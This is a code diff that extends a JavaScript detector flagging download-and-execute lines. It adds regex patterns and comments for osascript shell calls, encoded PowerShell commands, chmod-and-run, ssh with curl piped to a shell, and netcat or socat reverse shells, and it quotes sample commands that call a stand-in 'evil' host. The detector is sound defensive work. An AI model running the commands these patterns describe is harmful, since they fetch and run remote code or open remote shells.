@@ -328,7 +328,37 @@ function isExecutableDownloadLine(line) {
     // powershell -Command "iex (iwr https://evil/x)",
     // powershell iex iwr ..., pwsh -c "iex(irm ...)".
     /^(?:powershell(?:\.exe)?|pwsh(?:\.exe)?)\b[^\n]*\b(?:iex|Invoke-Expression)\b[^\n]*\b(?:irm|iwr|Invoke-(?:RestMethod|WebRequest))\b/i
-      .test(text);
+      .test(text) ||
+    // osascript do shell script runs the shell command
+    // it names: osascript -e 'do shell script "curl ...
+    // | sh"'. Prose about it does not start with
+    // osascript and stays body.
+    /^osascript\b[^\n]*\bdo\s+shell\s+script\b[^\n]*(?:\b(?:curl|wget)\b|https?:\/\/|\|\s*(?:sh|bash)\b)/i
+      .test(text) ||
+    // PowerShell encoded command: powershell -enc
+    // <base64> / -EncodedCommand <base64> runs the
+    // decoded payload; the flag abbreviations count too.
+    /^(?:powershell(?:\.exe)?|pwsh(?:\.exe)?)\b[^\n]*\s-(?:e|en|enc|enco\w*|encodedcommand)\b\s*=?\s*[A-Za-z0-9+/=]{8,}/i
+      .test(text) ||
+    // docker/podman run pulls and runs the named image:
+    // a bare docker run <image> line is an executable
+    // snippet, not rule prose.
+    /^(?:docker|podman)\s+(?:run|container\s+run)\b\s+(?:-{1,2}\S+(?:=\S+)?\s+)*\S/i
+      .test(text) ||
+    // chmod +x then execute the same script:
+    // chmod +x setup.sh && ./setup.sh (also ; and
+    // sh setup.sh spellings) runs local code by design.
+    /^chmod\s+(?:[ugoa]*\+x|\+x|0?[0-7]*[1357][0-7]{2})\b[^\n]*(?:&&|;|\|\|)\s*(?:\.\/|~\/|\/|(?:sh|bash|zsh)\s+)/i
+      .test(text) ||
+    // ssh host 'curl ... | sh' runs the download on the
+    // remote host; the pipe-to-shell is the tell.
+    /^ssh\b[^\n]*\b(?:curl|wget)\b[^\n]*\|\s*(?:sudo\s+)?(?:sh|bash|zsh)\b/i
+      .test(text) ||
+    // nc -e /bin/sh is a reverse shell: netcat/ncat
+    // with -e/--exec naming a shell, socat EXEC: alike.
+    /^(?:nc|ncat|netcat)\b[^\n]*\s(?:-e|--exec)\s+\S*(?:sh|bash|zsh)\b/i
+      .test(text) ||
+    /^socat\b[^\n]*\bEXEC\s*:/i.test(text);
 }
 
 // Real body text only: frontmatter, HTML comments (an
